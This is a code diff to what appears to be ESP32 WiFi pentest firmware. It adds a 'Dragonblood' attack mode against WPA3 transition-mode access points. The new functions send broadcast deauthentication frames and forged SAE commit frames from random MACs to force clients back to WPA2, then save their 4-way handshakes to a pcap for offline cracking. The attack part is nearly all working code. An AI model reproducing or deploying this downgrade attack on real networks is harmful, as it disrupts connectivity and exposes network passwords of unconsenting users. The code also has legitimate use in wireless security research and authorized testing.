@@ -2810,6 +2810,8 @@ void WiFiScan::StartScan(uint8_t scan_mode, uint16_t color) {
     RunProbeScan(scan_mode, color);
   else if ((scan_mode == WIFI_SCAN_SAE_COMMIT) || (scan_mode == WIFI_ATTACK_SAE_COMMIT))
     RunSAEScan(scan_mode, color);
+  else if (scan_mode == WIFI_ATTACK_DRAGONBLOOD)
+    RunDragonbloodScan(scan_mode, color);
   else if (scan_mode == WIFI_SCAN_DETECT_FOLLOW) {
     #ifdef HAS_BT
       RunBluetoothScan(scan_mode, color);
@@ -3200,6 +3202,10 @@ bool WiFiScan::shutdownBLE() {
 
 // Function to stop all wifi scans
 void WiFiScan::StopScan(uint8_t scan_mode) {
+  // Back leaves the mode without the loop running again, so the capture has to
+  // be flushed here. The restarting variant is handled by the loop itself.
+  if (dragonblood_active) finishDragonblood(true, false);
+
   #ifdef HAS_SD
     if ((currentScanMode == REMOTE_ID_SCAN_ALL) ||
         (currentScanMode == REMOTE_ID_SCAN_TARGET))
@@ -3245,6 +3251,7 @@ void WiFiScan::StopScan(uint8_t scan_mode) {
   (currentScanMode == WIFI_ATTACK_SLEEP) ||
   (currentScanMode == WIFI_ATTACK_SLEEP_TARGETED) ||
   (currentScanMode == WIFI_ATTACK_SAE_COMMIT) ||
+  (currentScanMode == WIFI_ATTACK_DRAGONBLOOD) ||
   (currentScanMode == WIFI_ATTACK_MIMIC) ||
   (currentScanMode == WIFI_ATTACK_RICK_ROLL) ||
   (currentScanMode == WIFI_ATTACK_FUNNY_BEACON) ||
@@ -6823,7 +6830,6 @@ void WiFiScan::displayAPStats() {
 void WiFiScan::displayWardriveStats() {
   #ifdef HAS_SCREEN
     #ifdef HAS_GPS
-      uint8_t line_count = 0;
       display_obj.tft.fillRect(0,
                               (STATUS_BAR_WIDTH * 2) + 1 + EXT_BUTTON_WIDTH,
                               TFT_WIDTH,
@@ -8840,7 +8846,6 @@ void WiFiScan::saeAttackLoop(uint32_t currentTime) {
     if (currentTime - this->last_ui_update >= 1000) {
       this->last_ui_update = millis();
 
-      uint8_t line_count = 0;
       display_obj.tft.fillRect(0,
                               (STATUS_BAR_WIDTH * 2) + 1 + EXT_BUTTON_WIDTH,
                               TFT_WIDTH,
@@ -8994,6 +8999,235 @@ bool WiFiScan::sendSAECommitFrame(uint8_t* targ_addr, uint8_t* src_addr) {
   this->data_frames++;
 
   return true;
+}
+
+// Dragonblood: deauth a transition-mode AP and break its SAE exchange with
+// forged commits until a client falls back to WPA2 and a 4-way handshake shows
+// up in the pcap. Everything rides the SAE commit builder and EAPOL sniffer.
+void WiFiScan::noteDragonbloodEapol(const char* client_mac) {
+  if (!dragonblood_active) return;
+
+  uint8_t mac[6];
+  convertMacStringToUint8(String(client_mac), mac);
+
+  dragonblood_eapol_total++;
+
+  for (uint8_t i = 0; i < dragonblood_client_count; i++) {
+    if (mac_cmp(dragonblood_clients[i].mac, mac)) {
+      dragonblood_clients[i].eapol++;
+      return;
+    }
+  }
+
+  if (dragonblood_client_count >= DRAGONBLOOD_CLIENT_MAX) return;
+
+  DragonbloodClient& client = dragonblood_clients[dragonblood_client_count];
+  memcpy(client.mac, mac, 6);
+  client.eapol = 1;
+  dragonblood_client_count++;
+}
+
+void WiFiScan::RunDragonbloodScan(uint8_t scan_mode, uint16_t color) {
+  int index = -1;
+  for (int i = 0; i < access_points->size(); i++) {
+    const AccessPoint ap = access_points->get(i);
+    if (!ap.selected) continue;
+    if (!marauder::dragonbloodApplicable(ap.rsn)) continue;
+    index = i;
+    break;
+  }
+
+  if (index < 0) {
+    Serial.println(F("Dragonblood: no applicable AP selected"));
+    this->StartScan(WIFI_SCAN_OFF, color);
+    return;
+  }
+
+  const AccessPoint ap = access_points->get(index);
+  memcpy(dragonblood_bssid, ap.bssid, 6);
+  dragonblood_channel = ap.channel;
+  dragonblood_ssid = ap.essid;
+  dragonblood_ap_index = index;
+  dragonblood_restore_channel = this->set_channel;
+  dragonblood_deauths = 0;
+  dragonblood_commits = 0;
+  dragonblood_eapol_total = 0;
+  dragonblood_client_count = 0;
+  memset(dragonblood_clients, 0, sizeof(dragonblood_clients));
+  dragonblood_started_ms = millis();
+  dragonblood_last_kick_ms = 0;
+  dragonblood_last_render_ms = 0;
+  dragonblood_active = true;
+
+  this->setLEDMode(MODE_ATTACK);
+
+  this->startPcap("dragonblood");
+  dragonblood_pcap_open = true;
+  dragonblood_pcap_name = buffer_obj.getFileName();
+
+  #ifdef HAS_SCREEN
+    this->setupScanDisplayArea(TFT_BLACK, color);
+    #ifdef HAS_FULL_SCREEN
+      display_obj.tft.fillRect(0, 16, SCREEN_WIDTH, 16, color);
+      display_obj.tft.drawCentreString("Dragonblood", SCREEN_WIDTH / 2, 16, 2);
+    #endif
+    this->prepareScanStage(TFT_GREEN, TFT_BLACK);
+  #endif
+
+  this->initMbedtls();
+
+  esp_wifi_init(&cfg);
+  #ifdef HAS_IDF_3
+    esp_wifi_set_country(&country);
+    esp_event_loop_create_default();
+  #endif
+  esp_wifi_set_ps(WIFI_PS_NONE);
+
+  // Lock to the target before the sniffer starts so the first kick already
+  // carries the right channel.
+  this->set_channel = dragonblood_channel;
+  this->setWiFiMode(WIFI_MODE_STA, eapolSnifferCallback);
+  this->changeChannel(dragonblood_channel);
+  this->send_deauth = false;
+  this->wifi_initialized = true;
+  this->initTime = millis();
+}
+
+void WiFiScan::dragonbloodLoop(uint32_t currentTime) {
+  if (!dragonblood_active) return;
+
+  // The AP list can be rebuilt under us; re-resolve the target by BSSID.
+  if (dragonblood_ap_index >= 0) {
+    if (dragonblood_ap_index >= access_points->size()) {
+      dragonblood_ap_index = -1;
+    } else {
+      const AccessPoint ap = access_points->get(dragonblood_ap_index);
+      if (!mac_cmp(ap.bssid, dragonblood_bssid)) dragonblood_ap_index = -1;
+    }
+  }
+
+  const uint32_t elapsed = currentTime - dragonblood_started_ms;
+
+  if (currentTime - dragonblood_last_kick_ms >= 250) {
+    dragonblood_last_kick_ms = currentTime;
+
+    uint8_t broadcast_mac[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+    this->sendDeauthFrame(dragonblood_bssid, dragonblood_channel, broadcast_mac);
+    dragonblood_deauths++;
+
+    for (int i = 0; i < 3; i++) {
+      uint8_t rand_source_mac[6];
+      generateRandomMac(rand_source_mac);
+      if (this->sendSAECommitFrame(dragonblood_bssid, rand_source_mac))
+        dragonblood_commits++;
+    }
+  }
+
+  #ifdef HAS_SCREEN
+    if (currentTime - dragonblood_last_render_ms >= 250) {
+      dragonblood_last_render_ms = currentTime;
+
+      display_obj.tft.fillRect(0,
+                               (STATUS_BAR_WIDTH * 2) + 1 + EXT_BUTTON_WIDTH,
+                               TFT_WIDTH,
+                               TFT_HEIGHT - STATUS_BAR_WIDTH + 1,
+                               TFT_BLACK);
+
+      #ifndef HAS_MINI_SCREEN
+        display_obj.tft.setCursor(0, (STATUS_BAR_WIDTH * 4) + CHAR_WIDTH + EXT_BUTTON_WIDTH);
+        display_obj.tft.setTextSize(2);
+      #else
+        display_obj.tft.setCursor(0, (STATUS_BAR_WIDTH * 3) + CHAR_WIDTH + EXT_BUTTON_WIDTH);
+        display_obj.tft.setTextSize(1);
+      #endif
+
+      display_obj.tft.setTextColor(TFT_CYAN, TFT_BLACK);
+      display_obj.tft.println(screenName(dragonblood_ssid));
+
+      display_obj.tft.setTextColor(TFT_WHITE, TFT_BLACK);
+      display_obj.tft.print(F("Ch: "));
+      display_obj.tft.println(dragonblood_channel);
+
+      display_obj.tft.setTextColor(TFT_GREEN, TFT_BLACK);
+      display_obj.tft.print(F("Deauth: "));
+      display_obj.tft.println(dragonblood_deauths);
+
+      display_obj.tft.setTextColor(TFT_YELLOW, TFT_BLACK);
+      display_obj.tft.print(F("Commit: "));
+      display_obj.tft.println(dragonblood_commits);
+
+      display_obj.tft.setTextColor(TFT_ORANGE, TFT_BLACK);
+      display_obj.tft.print(F("EAPOL: "));
+      display_obj.tft.println(dragonblood_eapol_total);
+
+      display_obj.tft.setTextColor(TFT_WHITE, TFT_BLACK);
+      display_obj.tft.print(F("Secs: "));
+      display_obj.tft.println(elapsed / 1000);
+    }
+  #endif
+
+  // A complete 4-way on the target ends the run early; PMF-required APs that
+  // never yield one fall back to the timeout.
+  if ((dragonblood_ap_index >= 0) &&
+      (dragonblood_ap_index < access_points->size()) &&
+      (this->getCompleteEapol(dragonblood_ap_index) > 0)) {
+    finishDragonblood(false);
+    return;
+  }
+
+  if (elapsed >= DRAGONBLOOD_TIMEOUT_MS) {
+    finishDragonblood(true);
+  }
+}
+
+void WiFiScan::finishDragonblood(bool timed_out, bool restart) {
+  if (!dragonblood_active) return;
+  dragonblood_active = false;
+
+  // Flush the tail of the capture before the radio goes down.
+  if (dragonblood_pcap_open) {
+    buffer_obj.save();
+    dragonblood_pcap_open = false;
+  }
+
+  if (restart) this->StartScan(WIFI_SCAN_OFF);
+
+  this->set_channel = dragonblood_restore_channel;
+  this->changeChannel(dragonblood_restore_channel);
+
+  const uint32_t eapol = dragonblood_eapol_total;
+
+  Serial.print(F("Dragonblood: "));
+  Serial.print(dragonblood_pcap_name);
+  Serial.print(F(" EAPOL="));
+  Serial.print(eapol);
+  Serial.print(F(" deauth="));
+  Serial.print(dragonblood_deauths);
+  Serial.print(F(" commit="));
+  Serial.println(dragonblood_commits);
+  if (timed_out) Serial.println(F("Dragonblood: timeout, no complete handshake"));
+
+  #ifdef HAS_SCREEN
+    if (restart) {
+      display_obj.tft.fillRect(0, TFT_HEIGHT / 3, TFT_WIDTH, TFT_HEIGHT / 3, TFT_BLACK);
+      display_obj.tft.setCursor(0, TFT_HEIGHT / 3);
+      display_obj.tft.setTextSize(1);
+
+      if (eapol > 0) {
+        display_obj.tft.setTextColor(TFT_GREEN, TFT_BLACK);
+        display_obj.tft.print(F("Saved "));
+        display_obj.tft.println(dragonblood_pcap_name);
+        display_obj.tft.println(String("EAPOL: ") + eapol);
+      } else {
+        display_obj.tft.setTextColor(TFT_RED, TFT_BLACK);
+        display_obj.tft.println(F("No EAPOL"));
+      }
+    }
+  #endif
+
+  #ifdef HAS_ACT_LED
+    digitalWrite(ACT_LED_PIN, LOW);
+  #endif
 }
 
 /*
@@ -10899,6 +11133,9 @@ void WiFiScan::eapolSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type)
 
     Serial.print(addr);
     Serial.println();
+
+    if (wifi_scan_obj.currentScanMode == WIFI_ATTACK_DRAGONBLOOD)
+      wifi_scan_obj.noteDragonbloodEapol(addr);
 
     // Get the handshake sequence number
     int key_info_offset = eapol_offset + 5;
@@ -13334,6 +13571,9 @@ void WiFiScan::main(uint32_t currentTime)
   }
   else if (currentScanMode == WIFI_ATTACK_SAE_COMMIT) {
     this->saeAttackLoop(currentTime);
+  }
+  else if (currentScanMode == WIFI_ATTACK_DRAGONBLOOD) {
+    this->dragonbloodLoop(currentTime);
   }
   else if (currentScanMode == WIFI_ATTACK_DEAUTH) {
     uint8_t broadcast_mac[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
